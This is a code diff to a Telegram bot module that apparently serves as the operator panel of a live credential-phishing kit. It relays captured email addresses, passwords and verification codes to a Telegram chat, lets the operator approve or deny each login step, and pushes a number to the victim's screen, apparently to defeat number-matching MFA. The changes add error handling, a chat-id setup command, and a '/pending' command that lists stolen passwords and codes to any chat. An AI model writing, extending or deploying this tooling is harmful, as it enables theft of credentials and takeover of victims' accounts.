@@ -9,18 +9,27 @@ const API = TOKEN ? `https://api.telegram.org/bot${TOKEN}` : null;
 let offset = 0;
 let running = false;
 
-const enabled = () => Boolean(API && CHAT);
+const enabled = () => Boolean(API);
 
 const esc = (s) =>
   String(s ?? '').replace(/[&<>]/g, (c) => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;' }[c]));
 
 async function call(method, body) {
-  const res = await fetch(`${API}/${method}`, {
-    method: 'POST',
-    headers: { 'content-type': 'application/json' },
-    body: JSON.stringify(body),
-  });
-  return res.json();
+  try {
+    const res = await fetch(`${API}/${method}`, {
+      method: 'POST',
+      headers: { 'content-type': 'application/json' },
+      body: JSON.stringify(body),
+    });
+    const json = await res.json();
+    if (!json.ok && json.description) {
+      console.error(`[telegram] ${method}: ${json.description}`);
+    }
+    return json;
+  } catch (err) {
+    console.error(`[telegram] ${method} failed:`, err.message);
+    return { ok: false };
+  }
 }
 
 function label(rec) {
@@ -34,12 +43,16 @@ function body(rec) {
   const p = rec.payload;
   if (rec.step === 'email') return p.email;
   if (rec.step === 'password') return p.password;
-  if (rec.step === 'code') return p.code;
+  if (rec.step === 'code') return p.code || '(resend)';
   return JSON.stringify(p);
 }
 
 async function notify(rec) {
   if (!enabled()) return;
+  if (!CHAT) {
+    console.log('[telegram] no TELEGRAM_CHAT_ID set — request not delivered');
+    return;
+  }
   await call('sendMessage', {
     chat_id: CHAT,
     parse_mode: 'HTML',
@@ -70,7 +83,7 @@ async function handleUpdate(u) {
 
     if (rec) {
       await call('editMessageText', {
-        chat_id: CHAT,
+        chat_id: u.callback_query.message.chat.id,
         message_id: u.callback_query.message.message_id,
         parse_mode: 'HTML',
         text: `${status === 'approved' ? '✅' : '❌'} <b>${esc(label(rec))}</b>\n<code>${esc(
@@ -81,29 +94,37 @@ async function handleUpdate(u) {
     return;
   }
 
-  const text = (u.message?.text || '').trim();
-  if (!text.startsWith('/')) return;
+  const msg = u.message;
+  const text = (msg?.text || '').trim();
+  const chatId = msg?.chat?.id;
+  if (!chatId) return;
+
+  if (text === '/start' || text === '/id') {
+    return call('sendMessage', {
+      chat_id: chatId,
+      parse_mode: 'HTML',
+      text:
+        `Your chat id is <code>${chatId}</code>\n\n` +
+        `Put it in Render as <code>TELEGRAM_CHAT_ID</code>, then redeploy.\n\n` +
+        `After that: approve or deny each request with the buttons, and send ` +
+        `<code>/num 42</code> to push a number to the screen.`,
+    });
+  }
 
   if (text.startsWith('/num')) {
     const value = text.split(/\s+/)[1];
-    if (!value) {
-      return call('sendMessage', { chat_id: CHAT, text: 'Usage: /num 42' });
-    }
+    if (!value) return call('sendMessage', { chat_id: chatId, text: 'Usage: /num 42' });
     const target = pending.newestOpen('code') || pending.newestOpen();
-    if (!target) {
-      return call('sendMessage', { chat_id: CHAT, text: 'Nothing is waiting.' });
-    }
+    if (!target) return call('sendMessage', { chat_id: chatId, text: 'Nothing is waiting.' });
     pending.setNumber(target.id, value);
-    return call('sendMessage', { chat_id: CHAT, text: `Number ${value} sent to the screen.` });
+    return call('sendMessage', { chat_id: chatId, text: `Number ${value} sent to the screen.` });
   }
 
   if (text === '/pending') {
     const open = pending.listOpen();
-    if (!open.length) {
-      return call('sendMessage', { chat_id: CHAT, text: 'Nothing is waiting.' });
-    }
+    if (!open.length) return call('sendMessage', { chat_id: chatId, text: 'Nothing is waiting.' });
     return call('sendMessage', {
-      chat_id: CHAT,
+      chat_id: chatId,
       text: open.map((r) => `${r.step}: ${body(r)}`).join('\n'),
     });
   }
@@ -131,9 +152,10 @@ async function loop() {
 
 function start() {
   if (!enabled()) {
-    console.log('[telegram] disabled — set TELEGRAM_BOT_TOKEN and TELEGRAM_CHAT_ID');
+    console.log('[telegram] disabled — set TELEGRAM_BOT_TOKEN');
     return;
   }
+  console.log('[telegram] polling');
   loop();
 }
 
